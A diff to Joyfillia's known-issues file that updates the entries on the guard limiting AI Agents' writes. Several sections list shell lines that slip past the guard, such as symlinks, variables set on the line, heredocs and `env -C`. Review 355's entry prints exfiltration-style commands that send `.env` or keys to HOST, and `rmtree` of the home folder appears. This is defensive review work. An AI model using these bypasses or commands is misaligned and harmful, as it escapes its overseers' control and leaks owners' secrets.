@@ -104,7 +104,7 @@ What costs time when building, each with how to spot it early. This page is the 
 
 - **Symptom:** a copy with unmerged work drops out of Joyfillia's list of copies.
 - **Cause:** where the engine's own copy feature was ever used in a Workspace's folder, the engine's tidy-up also looks at Joyfillia's copies there, takes Joyfillia's lock for an abandoned one, and archives a copy left untouched for 72 hours. It is archived, not deleted, and kept 30 days by default (brief 010).
-- **Fix:** bring the copy back from the engine's archive before the 30 days pass; nothing in Joyfillia does this yet.
+- **Fix:** bring the copy back from the engine's archive before the 30 days pass; new copies are locked against the tidy-up, and a put-away copy is brought back under Copies (brief 365).
 - **Spot it early:** a copy that was listed yesterday and is not today, in a folder where the engine's copies were used.
 
 
@@ -293,7 +293,7 @@ Closed by brief 318 (14 December 2026): an Agent's change to one asks the Owner.
 
 ## Nothing caps or lists a Session's copies (review 077)
 
-- **Symptom:** every Session "on its own copy" leaves a copy until it is merged or thrown away; they are not shown in Save and share.
+- **Symptom:** every Session "on its own copy" leaves a copy until it is merged or thrown away; they are listed under Copies with their size and age; nothing caps their number.
 - **Cause:** brief 040 builds the copy and its hold, not a list.
 - **Fix:** copies in Save and share, with their size and age. Owner: the orchestrator. Revisit: with stage 3's rest.
 - **Spot it early:** a Workspace's `.worktrees` folder that keeps growing.
@@ -327,7 +327,7 @@ Closed by brief 318 (14 December 2026): an Agent's change to one asks the Owner.
 
 ## Seen on the real app on 24 November, not yet a job (brief 103)
 
-- **Symptom:** (a) a skills card for a path inside the Workspace's folder is labelled "Outside the folder"; (b) in a message, a word that starts with / (like `/groups`) is dropped from what is sent; (c) a line break after a paragraph is lost in what is sent; (d) the app's own gateway start timed out on a busy computer and needed a start by hand, then Retry; (e) bringing back an earlier version of a note counts as the Owner's hand even when that version holds another program's lines (review 104, R3).
+- **Symptom:** (a) a skills card for a path inside the Workspace's folder is labelled "Outside the folder"; (b) in a message, a word that starts with / (like `/groups`) is dropped from what is sent; (c) a line break after a paragraph is lost in what is sent; (d) the app's own gateway start timed out on a busy computer and needed a start by hand, then Retry; ~~(e) bringing back an earlier version of a note counts as the Owner's hand~~ (closed by brief 320).
 - **Cause:** not looked for yet.
 - **Fix:** one brief for (a), one for (b) and (c) after reproducing each the way a person would. Owner: the orchestrator. Revisit: before stage 5 is called done.
 - **Spot it early:** the pictures `103-*.png` of the round.
@@ -529,7 +529,7 @@ Closed by brief 318 (14 December 2026): an Agent's change to one asks the Owner.
 - Three first-set plugins dead on load, keys that never reach a plugin, a doubled comment message, a false "Reaches nothing outside its box": brief 195.
 - **A first-set plugin that was removed cannot be put back from any screen.** For the Owner: a drawing (where "put back" lives). Until then only the add-on's own install code does it.
 - **The save window shows `x.bat` for a file saved as `x.bat.txt`** when the computer hides file endings. The file is safe; the name shown is the system's. Not ours to change; revisit if the save window can show the full name.
-- **Not run, three rounds in a row: the Boss's strip and the clash card.** It needs a team on a key and a staged clash: a job of its own, with the Owner's yes to the cost of the turns. Not run in round 4 either: sync cards (a signed-in account), a review that arrives (a real code-hosting site), a file dropped or pasted into a plugin.
+- **Not run in round 4:** (the Boss's strip and the clash card were seen on 14 December 2026) sync cards (a signed-in account), a review that arrives (a real code-hosting site), a file dropped or pasted into a plugin.
 - Free's limit of 5 Sessions stopped the round from opening a new one in "Zz check": the check workspace holds old Sessions. Close them before the next round.
 
 ## The cloud package's stop: what stays open after review 188, round 3 (25 November, brief 187)
@@ -541,13 +541,8 @@ Nothing calls `cloud_pack.make` yet. Before the first caller, in the brief that 
 - `go_on` accepts a press made with `object.__new__` (inside the process only); the count can be rewritten by whoever can write the data folder (the same trust as the Vault's own files; the place of each find moves into the store once brief 183 is on `main`); a new caller name needs its first row, or its first ask is stopped.
 - For Windows: whether the moved package keeps the Vault folder's label.
 
-## What stage 4's closing security review found (brief 358, 1 January 2027; open: stage 4 is blocked by the first two)
+## What stage 4's closing security review found (brief 358, 1 January 2027; closed by briefs 367, 368 and 369, `VERSION` 190)
 
-The review of 25 November (191) is closed but for what stands here; [358's Report](briefs/358-closing-security-review-of-stage-4.md) has the table.
-
-- **The wall between Workspaces opens to a name set on the line, and to a link made and used on one line.** `W="<other Workspace>"; cp a.txt "$W/AGENTS.md"` and `ln -s "W" b && cp a.txt b/AGENTS.md` go with no card, from an Agent that is no Member: instructions, notes, skills, or the whole folder moved. On `main` since the wall was built (25 November); the entries below that say "closed by step 2" for variables, `$'…'` and `HOME=` were wrong. Seen by the review at the guard's hook on Linux; the cause is read in the code by the orchestrator. Owner: brief 367.
-- **Inside a Workspace a skill changes with no card where `AGENTS.md` asks; a skill is trusted at a Session's start and read later; the card for either shows the path and never the words.** Owner: brief 368.
-- **The night can delete one Agent's Memory and keep another's reworded to match it;** a moved copy is deleted; "Rent is paid?" merges with "Rent is paid"; a Library item takes hidden signs (must close before the store opens, stage 7); a Memory can end as if the Owner had said it. Owner: brief 369.
 - **May stay open (the review's word):** a joiner between a Latin and an accented letter; the "could not save" line that never leaves (take it away after a later good save); the screen drawing again what the add-on drew; "Pay 1.5 Bob" beside "Pay 1.5 bob"; stale questions and `left_unread` not drawn; the "Merge" card does not say whose Memory stays; `install.py --remove-night` goes for an Agent.
 
 ## What stage 6's closing security review left (25 November, brief 192)
@@ -557,23 +552,17 @@ The review of 25 November (191) is closed but for what stands here; [358's Repor
 - **The first set is never updated:** a fix to one of its plugins never reaches a computer that already has it. Needs a design (how the nine are updated, and what the Owner sees). For the Owner.
 - For Windows and the real app: the hostile fixture under the real sandbox (the cloud has none); the review's list of six, on `origin/room/192-security-review-of-stage-6-reviewer-mmfi`.
 
-## The guard outside a Workspace: what step 2 closes (25 November, brief 196, review 202)
+## The guard outside a Workspace: what is still open (rewritten 1 January 2027, `VERSION` 190)
 
-**Corrected 1 January 2027 (review 358): step 2 is merged and did not close all of this.** Held now: `env -C`, `sudo -D`, `find -exec`, a heredoc, `eval`, a failed `cd`, the zip and tar modules. Still going: a name set or built on the line, `HOME=`, and most of "More writers". Owner: brief 367, which rewrites this section.
+Step 2 and brief 367 closed the list of review 202: a wrapper's own folder option, `~name`, a name set or built on the line, `HOME=`, `$'…'`, the folder a line stands in, a link made and used on one line, nine more writers, a heredoc handed to a shell, `env`, `eval` and `find -exec`. The old list is in this file's history. What goes still, or asks where it should refuse:
 
-Each is closed by step 2: brief 196 again, once brief 184's reader (`handed.py`) is on `main`; `own_places.py` then reads paths through it and through nothing else. Until then a non-Member can still write another Workspace's note, skill or files these ways (proven by review 202 on Linux):
-
-- **Block A, a wrapper's own folder option:** `env -C W`, `sudo -D W` and `sudo --chdir=W`, `Start-Process -WorkingDirectory W`, `start /D W`, `wsl --cd W`, `time -o W/…`, and `find … -exec`, `-execdir`, `-ok`: `folder._looked_through` drops the wrapper and its options (for `find`, the whole `find` and its folders) before the reader sees them. Closed by step 2.
-- **`~name` and `~-`:** `own_places._filled` knows `~` and `~/` only; `text_to_speech(output_path="~name/…")` fills `~name` itself. Closed by step 2.
-- **Variables (round 1's block 3):** a variable not set, `Z=ain; …br$Z…`, `br\ain`, `$'…\x61…'`; the same spellings also pass 183's own places (`config$Z.yaml`, `plugins$Z/a.py`, `.env$Z`). Closed by step 2.
-- **The folder a line stands in (review 202, round 4, finding 4):** a `cd` that fails (`cd W; cd /nonexistent; echo x > brain/Prices.md`), one in brackets or a pipe (`(cd /tmp)`, `cd /tmp | true`, `x=$(cd /tmp; pwd)`), one undone (`pushd W; pushd /tmp; popd`), and `Push-Location` are read as if they moved the work: what follows is judged from the wrong folder. Closed by step 2 (`own_places._moved`: once a line has stood in a Workspace, a `cd` that may not have happened does not take it out).
-- **The home set again in the line (finding 5):** `HOME=W; echo x > ~/brain/Prices.md`, `export HOME=…; cd`; `$home` and `$Home` in PowerShell, `${env:USERPROFILE}`, `%HOMEDRIVE%%HOMEPATH%`, `${HOME:-x}`, `$(echo ~)`, `$'…'`: brief 209 fills the home signs from the engine's own home only. Closed by step 2.
-- **More writers (finding 7):** `python3 -m zipfile|tarfile -e`, `sort --o` (the shortest start of a long name), the formatters (`prettier --write`, `black`, `ruff format`, `gofmt -w`, `clang-format -i`), `jar xf`, `wget2`, `gsed -i`, `duckdb`, `psql -o`, `pg_dump -f`, `mysqldump -r`, `gmake`/`ninja -C`, `bun --cwd`, `virtualenv`, `go -C`, `Out-File -FilePath:`, `iwr -o`, PowerShell's `sc` (brief 209: not added, `test_system.py` counts it as a system name), cmd's caret inside a word (`bra^in`: the splitter keeps it; the hold on a folder asks for it, `own_places` does not). A list of writers is a net. Closed by step 2.
-- **Python fed by a heredoc (review 202, round 4):** `python - <<EOF … EOF`, `python < x.py`, `node <<EOF`: the code is not on the command line, so `own_places._code_done` never sees it. Brief 184's reader (`handed.py`) reads what a shell hands a program. Closed by step 2.
-- **The copy rule reads no Mission state (round 5):** `teams.agent_copies` lists every copy a Mission gave the Agent, whatever the Mission's state. After the Mission is done, or after a `cd` into the copy, the Agent gets there what a Member standing there gets. Closed by step 2, with the Mission asked for its state.
-- **A program put before the command (round 5):** `eval`, `builtin`, `busybox` and `doas` are read through, and the wrappers in `own_places._NOT_READ_THROUGH` (`su`, `chroot`, `script`, `watch`, `flock`, `gsudo`, `runas`, `strace`…) ask. A wrapper on neither list still hides the command after it. Closed by step 2, by brief 184's reader.
-- **The standing folder or the home named alone in code (brief 209's rule, the Orchestrator's call):** `shutil.rmtree('.')` standing in a home that holds a Workspace, and `shutil.rmtree(os.path.expanduser('~'))`, go: a name alone in code reads. What code joins to the home is read from the home too (round 5); a path built from `os.getcwd()` stays 183's decision 4.
-- **Given up by the cut of send back 2, not step 2's:** an archive or a patch unpacked in the very folder the conversation stands in goes, when that folder holds a Workspace (a home folder): `tar xf a.tar`, `unzip a.zip`, `git apply p.diff`, `patch -p1 < p.diff` with nothing named. One whose content names `Documents/<Workspace>/brain/…` writes the note. The Owner's list of ordinary work asks for these to go; the ledger should hold the ruling. A program not known to write (`uniq in out`, `convert a b`, a script run from a file, a path handed through a loop variable read from a file) is let read, as the cut says.
+- A single file written to a place the line does not tell, with no telling name in it (ruling of 1 January: it would ask on ordinary work).
+- `mklink /J b %W%` alone: a link whose target is not told, and nothing written through it on that line.
+- A path split by `IFS` at its own space asks where it should refuse. `env -C "$W"` asks, as the whole path does.
+- **More writers:** a list of writers is a net; one not on it is let read (`black`, `uniq in out`, `convert a b`, a script run from a file).
+- **The standing folder or the home named alone in code** (`shutil.rmtree('.')`, `rmtree(expanduser('~'))`) goes, when the folder holds a Workspace.
+- **An archive or a patch unpacked in the very folder the conversation stands in** goes, when that folder holds a Workspace: the Owner's list of ordinary work asks for it.
+- What reviews 366, 376, 377 and 381 named and left is in their own entries below.
 
 ## The guard's store: what stays open after brief 183 (25 November)
 
@@ -1064,11 +1053,11 @@ Each was seen on the running test app, not read. None loses work. Owner of each:
 - The Windows-only roads of review 324 for instruction files (case, a trailing dot or space, streams, short names, links, long-path prefixes) are checked by the orchestrator before 318 merges; what is not checked is written in 318's Verification.
 - **Hosted Windows flakes seen on 14 December** (each failed once on the hosted machine and passes on the Owner's computer): `test_door.py::test_the_vaults_hand_over_never_fails_while_door_files_come_and_go`, `test_stand.py::test_two_real_gateways_at_once_get_two_folders_and_the_next_start_sweeps_both`. A branch that shows only these beside `main`'s names is run once more before it is judged. Owner: the orchestrator; revisit if either fails twice in a row.
 - **The whole add-on suite takes over four hours on the Owner's computer** (stopped at file 89 of 151 after three hours on 14 December). The whole suite is judged on the hosted Windows machine, by name against `main`; the Owner's computer runs the files a brief touches.
-- **A joiner between a plain Latin letter and an accented or Cyrillic one passes** the rule of brief 320 (a look-alike copy of a Memory; no hidden words). Owner: the closing review of stage 4.
+- **A joiner between a plain Latin letter and an accented or Cyrillic one passes** the rule of brief 320 (a look-alike copy of a Memory; no hidden words). May stay (383). Owner: the orchestrator.
 - **`history_copies.py`** was 726 lines, then 932: closed 16 December by brief 341 (551 lines; the writes of a merge are `merge_writes.py`, 404). Still open: `Sidebar.tsx` grew by 35 lines (debt 8). Owner: the next brief that touches it.
 - **A name for a new page that is empty after cleaning** puts the Memory on Notes with no sentence (brief 327). Owner: the Owner's eye on the day's page; a sentence if he wants one.
-- **"The Brain could not save something at 12:29"** stood on the Brain all afternoon of 14 December after one refused write in the morning. Whether the line should go away by itself is not decided. Owner: the closing review of stage 4.
-- **The screen draws again what the add-on already drew** on a card's lines (brief 328's builder; the drawing is not the same twice, review 325's nit). Nothing hides; a line already written by code stays so. Owner: the closing review of stage 4.
+- **"The Brain could not save something at 12:29"** stood on the Brain all afternoon of 14 December after one refused write in the morning. Whether the line should go away by itself is not decided. May stay (383). Owner: the orchestrator.
+- **The screen draws again what the add-on already drew** on a card's lines (brief 328's builder; the drawing is not the same twice, review 325's nit). Nothing hides; a line already written by code stays so. May stay (383). Owner: the orchestrator.
 - **`rg --pre PROGRAM` runs a program on every file it reads** (brief 329's builder). Since 329 the guard takes it for a writer in the settings and instruction-file rules; `own_places.py:2908` still uses its older, stricter list. For the threat model. Owner: review 332, then the orchestrator.
 
 ## Left open by brief 330, a long merge started at once (15 December 2026)
@@ -1207,13 +1196,9 @@ The same on `main`, or outside brief 351's list. A list cannot be complete (ledg
 - **On record as failing now and then under load, passing alone:** `test_own_places.py::test_ordinary_work_after_a_move_that_cannot_be_placed_goes` (30 December), beside `test_350_reads_through_a_start…` and `test_129…[substitution]`.
 - **Found by review 355 and not closed (31 December; none worse than before 354 but the second):** `aria2c --input-file=.env`, `-i.env` (the row matches only the spaced words); `wget -ehttp_proxy=HOST "http://localhost/?k=$K"` (a glued `-e` hides the proxy name; with `-e use_proxy=yes` in front it asked before 354 by accident and goes now); `xh HOST < .env` and `cat .env | xh HOST`, as `http` already (a redirected stdin is the body); `Start-BitsTransfer -TransferType UploadReply`, `1`, or a variable; `socat - EXEC:'…'` and `SYSTEM:'…'` (the quoted command is not read). Not checked by anyone: PowerShell splats, `proxychains`/`torsocks`, curl's long switches cut short (`--dat`).
 
-## Seven kept tests fail on `main` (found 31 December 2026 by the whole add-on suite; open, owner: brief 356)
+## Seven kept tests failed on `main` from 18 to 31 December 2026 (closed by brief 356, `VERSION` 190)
 
-- The whole add-on suite on `main` at `VERSION` 189, on this computer, 4 hours 6 minutes: 15,507 passed, 244 skipped, 20 xfailed, 10 failed. Three pass alone (`test_129…[substitution]`, `test_history_watch.py::test_a_call_whose_look_cannot_finish_in_time_is_held_and_a_card_says_so`, `test_sent_files.py::test_no_form_on_any_road_sends_a_refused_file_and_the_rest_arrives`).
-- Seven fail alone. Six since brief 350 (`799952a951e`, 18 December): `test_guard_fails_closed` (a command that reaches the data folder with Low off is refused, the test keeps "the Owner is asked"), `test_guard_from_outside` (a type's name), and four ordinary lines of review 199's 190 that gained the "cannot read" card (`echo 'select 1' | sqlite3 a.db`, `./gradlew build`, `./mvnw test`, `TMP=$(mktemp -d); cp saved.txt $TMP/`). One older, failing before brief 335 already: `start site/index.html`.
-- **Why nobody saw it:** briefs 350, 351 and 354 and the orchestrator's check ran the same hand-written list of 14 test files, and these three files were not on it. Brief 356 makes the list a file kept true by a test.
-- **Corrected 1 January 2027 by the builder of 356:** the orchestrator's "six since brief 350" was wrong (its "before" commit lacked brief 343). Only the made-path line and the two guard tests come from 350; the `sqlite3` pipe and a script that is not there ask by brief 343's own decisions; `start site/index.html` is a code fault since brief 335. In a real project, where `gradlew` exists, `./gradlew build` goes: it costs no card.
-- **Until 356 lands:** `start <file>` costs the Owner a card; nothing that asked before goes.
+Three hand-written runs skipped the same three test files. The list of files that hold the guard is now `joybot-engine/tests/guard_files.txt`, kept true by `test_guard_files.py`; the whole suite runs after every merge that changes the guard (ledger, 1 January). Three more fail only under load and pass alone: `test_129…[substitution]`, `test_history_watch.py::test_a_call_whose_look_cannot_finish_in_time_is_held_and_a_card_says_so`, `test_sent_files.py::test_no_form_on_any_road_sends_a_refused_file_and_the_rest_arrives`.
 
 ## Found by the plans of briefs 361 to 365 (1 January 2027; open, owner: the orchestrator, with stage 3's close)
 
@@ -1227,7 +1212,7 @@ The same on `main`, or outside brief 351's list. A list cannot be complete (ledg
 - **`start https://…` and `cmd //c start site/index.html` still cost a card** (brief 356, owner `handed.py`): too many cards, not a hole.
 - **The night asks nothing about the same words on two pages** (359; ruling of 1 January): they stand twice.
 - **A new Workspace with a folder has no `brain` folder until its first Memory or the first night** (359): harmless; look at it on the walk.
-- **In a folder with no history no Agent uses a Library skill, and on a copy of a folder none does either** (found by 370's builder with the real functions): the engine looks for a folder's skills only beside a `.git`, and a copy is not on the trust list. So a new Workspace shows "Added" for a skill nobody uses until brief 370 lands and says it. Owner: two briefs after 370: start the history when a skill is added (it is a first save nobody asked for: a ruling first); trust on a copy (tier 3).
+- **In a folder with no history no Agent uses a Library skill, and on a copy of a folder none does either** (found by 370's builder with the real functions): the engine looks for a folder's skills only beside a `.git`, and a copy is not on the trust list. So a new Workspace shows "Added" for a skill nobody uses; the Library says so (370). Owner: two briefs: start the history when a skill is added (it is a first save nobody asked for: a ruling first); trust on a copy (tier 3).
 - **A Memory's words can still look like Joyfillia's own at the end of a note's line** ("· The Owner corrected · 30 Dec"), and an Agent is only told which brackets are Joyfillia's (369). Marking a Memory's words on every line would be stronger; the format is pinned by a test and wants a ruling.
 - **The card that merges two Memories by hand does not see that one moved to another page after the card was drawn** (369).
 - **`test_the_key_check_holds_when_the_engine_removal_lets_a_key_through` fails by chance, about 1 run in 40, on `main` too** (found by 362's builder): a key whose random part holds a run of exactly 40 letters and digits is dropped with its line before the key check sees it (`health._AWS_SHAPED`). The key is still left out; the lines beside it stay. Rerun alone; a brief of its own.
@@ -1246,7 +1231,7 @@ The same on `main`, or outside brief 351's list. A list cannot be complete (ledg
 - A brace bomb in a word a wrapper strips (`env -u {a,b}{a,b}… true; F=AGENTS.md; echo x > "W/$F"`) turns a refusal into a card.
 - Another Workspace's file written by a heredoc or `<<<` handed to a shell, or by `perl -pi -e` with a filled-in name, asks an Agent that is no Member instead of refusing it.
 - `gcp -s` and `mount --bind` make links the guard does not follow.
-- Lines whose place is a name never set (`mv "$FILE" x/`, `chmod +x "$SCRIPT"`, `tar -C "$DEST"`, `git -C "$REPO" checkout`) will ask once 367 is in, and are refused in a Loop's run: the price of the rule, by the ruling of 1 January.
+- Lines whose place is a name never set (`mv "$FILE" x/`, `chmod +x "$SCRIPT"`, `tar -C "$DEST"`, `git -C "$REPO" checkout`) ask since 367, and are refused in a Loop's run: the price of the rule, by the ruling of 1 January.
 
 ## Named by reviews 366 and 377 and by briefs 367 and 368, and left (1 January 2027; open, owner: the next guard brief)
 
